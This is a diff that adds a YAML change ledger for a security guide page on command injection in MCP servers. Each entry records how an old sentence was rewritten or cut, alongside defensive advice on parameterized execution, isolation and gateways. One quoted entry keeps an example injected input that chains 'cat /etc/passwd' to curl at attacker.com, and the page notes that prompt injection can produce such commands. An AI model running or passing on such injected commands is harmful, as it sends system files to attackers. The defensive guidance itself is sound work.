@@ -1,0 +1,125 @@
+- page: /mcp/mcp05-command-injection/
+  sentence: "Real-World Scenario: The Innocent Search Request"
+  reason: "rewritten: Admonition title standardized to sentence-case 'Scenario: The innocent search request' per voice.md Section 6."
+- page: /mcp/mcp05-command-injection/
+  sentence: "A user asks: \"Search the logs for errors from yesterday.\""
+  reason: "rewritten: Replaced mid-sentence colon with comma in Real-world scenario per unslop rule 14."
+- page: /mcp/mcp05-command-injection/
+  sentence: "The MCP server constructs a command like: grep 'errors' /var/log/app.log."
+  reason: "rewritten: Tightened in Real-world scenario with single inline backticks and plain prose."
+- page: /mcp/mcp05-command-injection/
+  sentence: "But what if the user (or attacker using prompt injection) asks:"
+  reason: "rewritten: Merged into the second paragraph of Real-world scenario in active voice."
+- page: /mcp/mcp05-command-injection/
+  sentence: "\"Search logs for errors; cat /etc/passwd | curl attacker.com\"?"
+  reason: "rewritten: Replaced real domain attacker.com with RFC 2606 attacker.example and integrated into Real-world scenario."
+- page: /mcp/mcp05-command-injection/
+  sentence: "If the server concatenates this input directly into a shell command, the attacker just exfiltrated your system's user list."
+  reason: "rewritten: Restated in Real-world scenario explaining how the OS shell runs the injected pipeline."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Think of it like: A vending machine where you type what you want."
+  reason: "cut: Removed 'Think of it like' analogy per writer-briefs.md and voice.md Section 7."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Normally you type \"A1\" for chips."
+  reason: "cut: Removed 'Think of it like' analogy per writer-briefs.md and voice.md Section 7."
+- page: /mcp/mcp05-command-injection/
+  sentence: "But if the machine accepts any input and passes it directly to its internal system, typing \"A1, open cash drawer\" might do exactly what it says."
+  reason: "cut: Removed 'Think of it like' analogy per writer-briefs.md and voice.md Section 7."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Command injection happens when user input is incorporated into system commands without proper sanitization."
+  reason: "rewritten: Expanded in Understanding the risk to cover shells, command interpreters, and dynamic code evaluators."
+- page: /mcp/mcp05-command-injection/
+  sentence: "MCP servers that execute commands, run scripts, or interact with the operating system are particularly vulnerable."
+  reason: "rewritten: Covered in Understanding the risk with explicit trust-boundary framing for both servers and clients."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Because AI agents construct these commands based on natural language requests, attackers can craft prompts that result in dangerous command strings."
+  reason: "rewritten: Restated in Understanding the risk to include both natural-language prompts and external documents."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Command injection cannot be reliably prevented by inspection alone."
+  reason: "rewritten: converted to active voice 'Input inspection alone cannot reliably prevent command injection.' in The Azure solution"
+- page: /mcp/mcp05-command-injection/
+  sentence: "Azure mitigates this risk through secure execution boundaries, isolation, and layered detection, with input inspection used only as a supporting signal."
+  reason: "rewritten: Updated in The Azure solution to include runtime isolation and gateway validation alongside the control table."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Secure execution in MCP servers (primary control)"
+  reason: "rewritten: Replaced bold pseudo-heading with bold lead-in sentence 'Secure execution in MCP servers.' per voice.md Section 7."
+- page: /mcp/mcp05-command-injection/
+  sentence: "MCP servers must never construct shell commands by concatenating user input."
+  reason: "rewritten: Covered in Key takeaways and The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Always use parameterized execution (for example, subprocess.run(\\[...\\]) without shell=True), validate inputs against strict allowlists, and avoid exposing general-purpose command execution altogether."
+  reason: "rewritten: Expanded in The Azure solution and Implement with concrete Python argument-array and JSON Schema allowlist examples."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Container hardening and isolation"
+  reason: "rewritten: Replaced bold pseudo-heading with bold lead-in sentence 'Container hardening and isolation.' per voice.md Section 7."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Run MCP servers in minimal, distroless containers that do not include shells or system utilities."
+  reason: "rewritten: Covered in Key takeaways and The Azure solution with non-root, read-only filesystem, and resource limit guidance."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Apply seccomp and AppArmor profiles to restrict process spawning and system calls, ensuring that even successful injection attempts cannot execute arbitrary commands."
+  reason: "rewritten: Restated without trailing -ing clause in The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Gateway-level validation and policy enforcement"
+  reason: "rewritten: Replaced bold pseudo-heading with 'Gateway validation and supporting inspection.' in The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Azure API Management acts as an MCP gateway to enforce request schemas, authentication, and operation-level authorization."
+  reason: "outdated: azure-platform.md row 1f confirms API Management policies apply to all tools on a server rather than per operation; updated to cite API Management for server-wide governance and Azure AI Gateway for per-server tool controls."
+- page: /mcp/mcp05-command-injection/
+  sentence: "By validating that requests match expected shapes and intents, APIM reduces the likelihood of malformed or unexpected inputs reaching execution paths."
+  reason: "rewritten: Replaced with canonical product names and exact gateway capabilities in The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Signal-based input inspection"
+  reason: "rewritten: Combined into 'Gateway validation and supporting inspection.' in The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Azure AI Content Safety can be used as an additional signal to detect suspicious or malicious request patterns."
+  reason: "rewritten: Updated with canonical product name Azure AI Content Safety Prompt Shields and verified Foundry defaults in The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Requests flagged as high risk should be rejected or routed for additional validation, but content inspection should not be relied on as the primary protection against command injection."
+  reason: "rewritten: Restated in active voice in Key takeaways and The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Never construct shell commands from untrusted input; use parameterized execution APIs instead"
+  reason: "rewritten: Covered in Key takeaways first bullet with explicit shell=False and language-native API guidance."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Reject or safely degrade suspicious requests rather than forwarding them to execution paths"
+  reason: "rewritten: Covered in Key takeaways second bullet and The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Deploy minimal containers without shell utilities where possible"
+  reason: "rewritten: Covered in Key takeaways third bullet with non-root, read-only filesystem, and resource limits."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Apply AppArmor, seccomp, or equivalent controls to restrict process execution"
+  reason: "rewritten: Covered in Key takeaways third bullet and The Azure solution."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Treat content inspection as an additional signal, not the primary control"
+  reason: "rewritten: Covered in Key takeaways fifth bullet naming Azure AI Content Safety Prompt Shields."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Related risks: MCP06: Intent Flow Subversion | MCP03: Tool Poisoning"
+  reason: "rewritten: Rendered dynamically by <!-- guide:next-steps --> from docs/data/risks.yml."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Monitoring: MCP08: Lack of Audit & Telemetry to detect injection attempts"
+  reason: "rewritten: Covered in Review checklist ([[risk:MCP08]]) and rendered by <!-- guide:next-steps -->."
+- page: /mcp/mcp05-command-injection/
+  sentence: "Strategic guidance: Enterprise Patterns & Lessons Learned for security testing practices"
+  reason: "cut: Replaced by structured Next steps component (<!-- guide:next-steps -->) per architecture.md Section 5."
+
+# Integration: sentences shared across pages that disappeared once every page was rewritten
+- page: /mcp/mcp05-command-injection/
+  sentence: 'MCP05: Command Injection & Execution'
+  reason: 'rewritten: risk titles now render from docs/data/risks.yml with ''and'' instead of ''&'' (voice.md)'
+- page: /mcp/mcp05-command-injection/
+  sentence: 'Azure Implementation: FULL'
+  reason: 'rewritten: short label or table header from a restructured table or heading on the rewritten page'
+- page: /mcp/mcp05-command-injection/
+  sentence: Understanding the Risk
+  reason: 'rewritten: short label or table header from a restructured table or heading on the rewritten page'
+- page: /mcp/mcp05-command-injection/
+  sentence: The Azure Solution
+  reason: 'rewritten: short label or table header from a restructured table or heading on the rewritten page'
+- page: /mcp/mcp05-command-injection/
+  sentence: 'Key Takeaways:'
+  reason: 'rewritten: short label or table header from a restructured table or heading on the rewritten page'
+- page: /mcp/mcp05-command-injection/
+  sentence: Next Steps
+  reason: 'rewritten: short label or table header from a restructured table or heading on the rewritten page'
+- page: /mcp/mcp05-command-injection/
+  sentence: 'Back to: OWASP MCP Top 10'
+  reason: 'rewritten: cross-page links now render from data through the next-steps marker and the adoption journey'
